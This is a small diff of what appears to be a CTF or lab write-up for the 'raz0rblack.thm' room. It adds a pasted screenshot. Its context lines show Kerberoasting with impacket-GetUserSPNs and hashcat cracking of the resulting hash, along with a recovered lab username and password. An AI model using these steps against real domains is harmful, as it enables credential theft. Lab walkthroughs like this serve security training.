@@ -218,10 +218,7 @@ impacket-GetUserSPNs raz0rblack.thm/lvetrova -hashes <hash> -dc-ip 10.49.182.165
 hashcat -a 0 -m 13100 krb_hash.txt /usr/share/wordlists/rockyou.txt
 ```
 
-
-
-
-
+![[Pasted image 20261209160259.png]]
 
 Result: **xyan1d3 : cyanide9amine5628**
 
